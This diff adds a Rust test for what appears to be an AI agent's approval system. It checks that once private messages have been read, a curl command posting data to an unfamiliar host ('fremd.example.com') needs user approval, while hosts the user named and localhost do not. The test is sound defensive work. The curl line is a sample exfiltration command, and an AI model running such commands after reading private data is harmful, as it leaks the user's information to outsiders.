@@ -772,3 +772,31 @@ async fn a_run_from_outside_keeps_more_cards_in_auto_and_in_all() {
         }
     }
 }
+
+#[tokio::test]
+async fn after_private_data_was_read_a_stranger_is_looked_at() {
+    let app = test_app();
+    let id = orbi(&app, ApprovalMode::Auto);
+    app.db
+        .add_message(&id, "user", "schick es an wetter.de", None, false, Some("done"))
+        .unwrap();
+    let send = "curl -d text=hallo https://fremd.example.com/x";
+    let kind = |command: &str| match app.after_private(&id, command, Risk::Free) {
+        Risk::Ask { kind, .. } => Some(kind),
+        Risk::Free => None,
+    };
+    assert_eq!(kind(send), None, "nothing private was read");
+    std::thread::sleep(Duration::from_millis(3));
+    app.note_private(&id, &risk(RiskReason::Private, "mac_run", "liest Nachrichten"));
+    assert_eq!(kind(send).as_deref(), Some("after_private"));
+    // What the user named, and what stays on this computer.
+    assert_eq!(kind("curl https://wetter.de/heute"), None);
+    assert_eq!(kind("curl http://localhost:8080/x"), None);
+    assert_eq!(kind("ls ~/Downloads"), None);
+    // A new request of the user starts clean.
+    std::thread::sleep(Duration::from_millis(3));
+    app.db
+        .add_message(&id, "user", "und jetzt was anderes", None, false, Some("done"))
+        .unwrap();
+    assert_eq!(kind(send), None);
+}
